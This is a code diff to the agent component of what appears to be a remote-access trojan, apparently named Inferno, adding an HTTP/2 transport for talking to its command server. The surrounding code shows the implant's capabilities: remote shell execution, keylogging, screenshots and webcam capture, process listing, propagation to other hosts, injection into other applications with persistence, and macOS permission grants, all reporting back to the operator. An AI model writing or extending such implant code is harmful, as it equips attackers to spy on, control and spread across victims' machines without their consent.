@@ -10,6 +10,9 @@
 #ifdef _WIN32
 #include "../include/CameraCapture.hpp"
 #endif
+#ifdef INFERNO_HAVE_NGHTTP2
+#include "../include/Http2Client.hpp"
+#endif
 #include <iostream>
 #include <cstdio>
 #include <cstdlib>
@@ -94,13 +97,29 @@ static bool mkdirRecursive(const std::string& path) {
 }
 #endif
 
-Agent::Agent() : m_server_ip("127.0.0.1"), m_server_port(4242), m_state(AgentState::INIT), m_running(false), m_persistence_installed(false), m_reconnect_delay(MIN_BACKOFF) {}
+static std::unique_ptr<ITransport> createTransport(TransportType type) {
+    if (type == TransportType::HTTP2) {
+#ifdef INFERNO_HAVE_NGHTTP2
+        return std::make_unique<Http2Client>();
+#else
+        std::fprintf(stderr, "[Agent] HTTP/2 transport requested but nghttp2 not available, falling back to TCP\n");
+        return std::make_unique<Socket>();
+#endif
+    }
+    return std::make_unique<Socket>();
+}
+
+Agent::Agent()
+    : m_server_ip("127.0.0.1"), m_server_port(4242), m_state(AgentState::INIT),
+      m_transport(createTransport(TransportType::TCP)),
+      m_running(false), m_persistence_installed(false), m_reconnect_delay(MIN_BACKOFF) {}
 
 Agent::Agent(const std::string& server_ip, uint16_t server_port,
-             const std::string& binary_path)
+             const std::string& binary_path, TransportType transport_type)
     : m_server_ip(server_ip), m_server_port(server_port), m_binary_path(binary_path),
-      m_state(AgentState::INIT), m_running(false),
-      m_persistence_installed(false), m_reconnect_delay(MIN_BACKOFF) {}
+      m_state(AgentState::INIT),
+      m_transport(createTransport(transport_type)),
+      m_running(false), m_persistence_installed(false), m_reconnect_delay(MIN_BACKOFF) {}
 
 Agent::~Agent() {
     stop();
@@ -150,10 +169,17 @@ void Agent::handleInit() {
 
 void Agent::handleConnecting() {
     std::cout << "[Agent] Attempting to connect to " << m_server_ip << ":" << m_server_port << "..." << std::endl;
-    if (m_socket.connectTo(m_server_ip, m_server_port)) {
+    if (m_transport.connect(m_server_ip, m_server_port)) {
         std::cout << "[Agent] Connection established." << std::endl;
         m_reconnect_delay = MIN_BACKOFF;
         m_state = AgentState::CONNECTED;
+
+        // HTTP/2: agent must initiate all streams, so send SYS_RES_INFO proactively
+        if (m_transport.transport().type() == TransportType::HTTP2) {
+            std::string info = getSystemInfo();
+            m_transport.sendPacket(static_cast<uint16_t>(Opcode::SYS_RES_INFO), info);
+            std::cout << "[Agent] Sent system info via HTTP/2" << std::endl;
+        }
     } else {
         // Exponential backoff with jitter
         thread_local std::mt19937 rng(std::random_device{}());
@@ -183,18 +209,28 @@ void Agent::handleConnected() {
 }
 
 void Agent::handleListening() {
-    std::vector<uint8_t> buffer;
-    ssize_t bytes = m_socket.receiveData(buffer, 4096);
+    static auto last_poll = std::chrono::steady_clock::now();
+    uint8_t raw_buf[4096];
+    int n = m_transport.recvRaw(raw_buf, sizeof(raw_buf));
 
-    if (bytes <= 0) {
+    if (n == 0 && m_transport.transport().type() == TransportType::HTTP2) {
+        auto now = std::chrono::steady_clock::now();
+        if (std::chrono::duration_cast<std::chrono::seconds>(now - last_poll).count() >= 2) {
+            last_poll = now;
+            m_transport.sendPacket(static_cast<uint16_t>(Opcode::PONG), "");
+        }
+        return;
+    }
+
+    if (n <= 0) {
         std::cerr << "[Agent] Connection lost.\n";
-        m_socket.close();
+        m_transport.disconnect();
         m_state = AgentState::CONNECTING;
         return;
     }
 
     // Accumulate in member buffer (handles TCP fragmentation)
-    m_receive_buffer.insert(m_receive_buffer.end(), buffer.begin(), buffer.end());
+    m_receive_buffer.insert(m_receive_buffer.end(), raw_buf, raw_buf + n);
 
     // Sliding buffer loop: process ALL complete packets in the buffer
     while (true) {
@@ -205,12 +241,12 @@ void Agent::handleListening() {
             if (f) {
                 std::fprintf(f, "loop: buf=%zu malleable=%s\n",
                             m_receive_buffer.size(),
-                            m_socket.hasSessionKey() ? "yes" : "no");
+                            m_transport.hasSessionKey() ? "yes" : "no");
                 ::fclose(f);
             }
         }
 
-        auto packet_opt = m_socket.receivePacket(m_receive_buffer);
+        auto packet_opt = m_transport.receivePacket(m_receive_buffer);
         if (!packet_opt.has_value()) {
             // Legacy resync: discard bytes that don't start with 0xDEADBEEF
             const uint32_t magic =
@@ -260,7 +296,7 @@ void Agent::handleDispatching(Packet&& packet) {
         }
 
         std::string info = getSystemInfo();
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::SYS_RES_INFO), info);
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::SYS_RES_INFO), info);
 
         // Tier 2: scan for injectable apps and report all targets to server
         std::string scan_report = "none||0|0";
@@ -321,7 +357,7 @@ void Agent::handleDispatching(Packet&& packet) {
             std::cerr << "[Agent] Scanner failed with unknown error" << std::endl;
             scan_report = "none||0|0";
         }
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::SCAN_RESULT), scan_report);
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::SCAN_RESULT), scan_report);
     } else if (opcode == static_cast<uint16_t>(Opcode::PROC_LIST_REQ)) {
         handleProcessDiscovery();
     } else if (opcode == static_cast<uint16_t>(Opcode::CMD_EXEC)) {
@@ -337,7 +373,7 @@ void Agent::handleDispatching(Packet&& packet) {
                 m_keylog_pending_data.clear();
             }
         }
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::PONG), pong_payload);
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::PONG), pong_payload);
     } else if (opcode == static_cast<uint16_t>(Opcode::KEYLOG_START)) {
         handleKeylogStart();
     } else if (opcode == static_cast<uint16_t>(Opcode::KEYLOG_STOP)) {
@@ -447,14 +483,14 @@ void Agent::handlePropagation(Packet&& packet) {
     payload.push_back(static_cast<uint8_t>(out_len & 0xFF));
     payload.insert(payload.end(), result.output.begin(), result.output.begin() + output_size);
 
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::PROPAGATE_RES),
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::PROPAGATE_RES),
                          std::string(payload.begin(), payload.end()));
 }
 
 void Agent::handleInjection(Packet&& packet) {
     const auto& raw = packet.getPayload();
     if (raw.empty()) {
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::INJECT_RES), "empty|empty|0|0");
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::INJECT_RES), "empty|empty|0|0");
         return;
     }
 
@@ -569,7 +605,7 @@ void Agent::handleInjection(Packet&& packet) {
                        + std::to_string(static_cast<int>(target.capability)) + "|"
                        + (success ? "1" : "0");
 
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::INJECT_RES), result);
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::INJECT_RES), result);
 
     if (success) {
         persistInjectedAgent(m_server_ip, m_server_port, target_path);
@@ -604,7 +640,7 @@ void Agent::handleScreenshot() {
     payload.push_back(static_cast<uint8_t>(sz & 0xFF));
     payload.insert(payload.end(), result.jpeg_data.begin(), result.jpeg_data.end());
 
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
                          std::string(payload.begin(), payload.end()));
     if (result.success) {
         std::cout << "[Agent] Screenshot captured (" << w << "x" << h
@@ -640,14 +676,14 @@ void Agent::handleCameraCapture() {
     payload.push_back(static_cast<uint8_t>(sz & 0xFF));
     payload.insert(payload.end(), result.jpeg_data.begin(), result.jpeg_data.end());
 
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
                          std::string(payload.begin(), payload.end()));
     std::cout << "[Agent] Camera captured (" << w << "x" << h
               << ", " << sz << " bytes)" << std::endl;
 #else
     std::vector<uint8_t> payload(14, 0);
     payload[1] = 1;
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::SCREENSHOT_RES),
                          std::string(payload.begin(), payload.end()));
     std::fprintf(stderr, "[Agent] Camera not supported on this platform\n");
 #endif
@@ -668,7 +704,7 @@ void Agent::handleTccGrant(Packet&& packet) {
     result_str = bundle_id + "|0";
 #endif
 
-    m_socket.sendPacket(static_cast<uint16_t>(Opcode::TCC_GRANT_RES), result_str);
+    m_transport.sendPacket(static_cast<uint16_t>(Opcode::TCC_GRANT_RES), result_str);
 }
 
 #ifdef INFERNO_TESTING
@@ -761,7 +797,7 @@ void Agent::handleShellExecution(Packet&& packet) {
         payload.push_back(static_cast<uint8_t>(len & 0xFF));
         payload.insert(payload.end(), data.begin(), data.end());
 
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::CMD_RES),
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::CMD_RES),
                              std::string(payload.begin(), payload.end()));
     };
 
@@ -831,7 +867,7 @@ void Agent::handleProcessDiscovery() {
             payload.insert(payload.end(), list[i].name.begin(), list[i].name.end());
         }
 
-        m_socket.sendPacket(static_cast<uint16_t>(Opcode::PROC_LIST_RES),
+        m_transport.sendPacket(static_cast<uint16_t>(Opcode::PROC_LIST_RES),
                              std::string(payload.begin(), payload.end()));
     }
 }
